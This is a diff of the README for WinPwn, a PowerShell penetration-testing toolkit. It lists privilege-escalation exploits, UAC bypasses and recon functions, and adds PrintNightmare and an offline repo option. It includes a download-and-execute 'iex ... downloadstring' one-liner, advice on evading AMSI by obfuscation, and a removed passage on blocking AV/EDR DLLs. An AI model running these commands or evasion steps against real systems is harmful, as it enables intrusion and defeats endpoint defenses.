@@ -1,5 +1,9 @@
 [![](https://img.shields.io/badge/Donate-Bitcoin-blue.svg?style=flat)](https://blockchain.info/address/1MXReD1F4w5SUXK3phLVJ5M8KrXJHfecmZ)
 
+# Sponsored by
+
+[<img src="https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/master/images/happy_alp.png" width="300" height="300">](https://www.bluebastion.net/) &emsp; &emsp; &emsp;
+
 # WinPwn
 In many past internal penetration tests I often had problems with the existing Powershell Recon / Exploitation scripts due to missing proxy support. I also often ran the same scripts one after the other to get information about the current system and/or the domain. To automate as many internal penetrationtest processes (reconnaissance as well as exploitation) and for the proxy reason I wrote my own script with automatic proxy recognition and integration. 
 The script is mostly based on well-known large other offensive security Powershell projects.
@@ -12,14 +16,6 @@ Just Import the Modules with:
 `iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/master/WinPwn.ps1')`
 
 To bypass AMSI take one of the existing [bypass techniques](https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell), find the AMSI [trigger](https://github.com/RythmStick/AMSITrigger) and manually change it in the bypass function or encode the trigger string. Alternatively obfuscate the whole script. 
-
-If you are using `ObfusWinPwn.ps1` - its now making use of the project https://amsi.fail/ by [Flangvik](https://github.com/Flangvik), i am not responsible for the code hosted there - but the project is cool so im supporting it here.
-
-To spawn a new protected PowerShell Process that is set to run with BLOCK_NON_MICROSOFT_BINARIES_ALWAYS_ON process mitigation:
-
-`iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/master/Obfus_SecurePS_WinPwn.ps1')`
-
-This prevents non-microsoft DLLs (e.g. AV/EDR products) to load into PowerShell.
 
 If you find yourself stuck on a windows system with no internet access - no problem at all, just use `Offline_Winpwn.ps1`, the most important scripts and executables are included.
 
@@ -80,6 +76,8 @@ Functions available after Import:
   * CVE-2020-0638 - February 2020 - x64 only!
   * CVE-2020-0796 - SMBGhost
   * CVE-2020-0787 - March 2020 - all windows versions
+  * CVE-2021-34527/CVE-2021-1675 - June 2021 - PrintNightmare
+  * CVE-2021-40449 - CallbackHell - October 2021
   * Juicy-Potato Exploit
   * itm4ns Printspoofer
 * #### `UACBypass` ->
@@ -105,7 +103,8 @@ Functions available after Import:
 * #### `Bluekeep` -> Bluekeep Scanner for domain systems
 
 Without parameters, most of the functions can only be used from an interactive shell. So i decided to add the parameters `-noninteractive` and `-consoleoutput` to make the script usable from 
-an asynchronous C2-Framework like Empire, Covenant, Cobalt Strike or others. They can be used as follows:
+an asynchronous C2-Framework like Empire, Covenant, Cobalt Strike or others.
+Additionally the `-repo` parameter was added to use WinPwn with all its features from a local repository. They can be used as follows:
 
 Usage: 
 
@@ -138,6 +137,23 @@ Examples:
 																			   
 `Dotnetsearch -consoleoutput -noninteractive`						    -> Search in `C:\Program Files\` and `C:\Program Files (x86)\` for .NET assemblies
 
+`WinPwn -repo http://192.168.1.10:8000/WinPwn_Repo`					-> Use a local webserver as offline repo to use WinPwn without internet access	
+
+Get_WinPwn_Repo.sh:
+
+Usage:
+./Get_WinPwn_Repo.sh {Option}
+
+Example:
+./Get_WinPwn_Repo.sh --install
+
+Options:
+--install             Download the repository and place it to ./WinPwn_Repo/
+--remove              Remove the repository ./WinPwn_Repo/
+--reinstall           Remove the repository and download a new one to ./WinPwn_Repo/
+--start-server        Start a python HTTP server on port 8000
+--help                Show this help
+
 ## TO-DO
 - [x] Some obfuskation
 - [x] More obfuscation
@@ -166,7 +182,7 @@ Examples:
 - [X] [NETSPI](https://github.com/NetSPI/) - PowerUpSQL
 - [X] [Cn33liz](https://github.com/Cn33liz/) - p0wnedShell
 - [X] [rasta-mouse](https://github.com/rasta-mouse/) - AmsiScanBufferBypass
-- [X] [l0ss](https://github.com/l0ss/) - Grouper2
+- [X] [l0ss](https://github.com/l0ss/) - Grouper2,Snaffler,Grouper3
 - [X] [dafthack](https://github.com/dafthack/) - DomainPasswordSpray
 - [X] [enjoiz](https://github.com/enjoiz/Privesc) - PrivEsc
 - [X] [itm4n](https://github.com/itm4n) - Invoke-PrivescCheck & PrintSpoofer
@@ -183,6 +199,16 @@ Examples:
 - [X] [vletoux](https://github.com/vletoux) - PingCastle Scanners
 - [X] [NCCGroup + BC-Security](https://github.com/BC-SECURITY/Invoke-ZeroLogon) - ZeroLogon Scanner
 - [X] [All people working on Bloodhound](https://github.com/BloodHoundAD) - SharpHound Collector
+- [X] [klezVirus](https://github.com/klezVirus) - SharpLdapRelayScan
+- [X] [cube0x0](https://github.com/cube0x0) - LdapSignCheck + other toolings
+- [X] [@s4ntiago_p](https://twitter.com/s4ntiago_p) - NanoDump
+- [X] [@thefLinkk](https://twitter.com/thefLinkk) - Handlekatz
+- [X] [@Mayyhem](https://github.com/Mayyhem/SharpSCCM) - SharpSCCM
+- [X] [@cube0x0](https://github.com/cube0x0/LdapSignCheck) - LdapSignCheck
+- [X] [@klezVirus](https://github.com/klezVirus/SharpLdapRelayScan) - SharpLdapRelayScan
+- [X] [@HarmJ0y, @leechristensen, @CCob](https://github.com/GhostPack/Certify/) - Certify
+- [X] [@Yudasm](https://github.com/Friends-Security/ShadowHound) - ShadowHound
+- [X] [Many more people in the Community](https://github.com/search?q=infosec) - I'm sure, that I've forgotten many other invididuals who indirectly contributed into this Script
 
 ## Stargazers over time
 
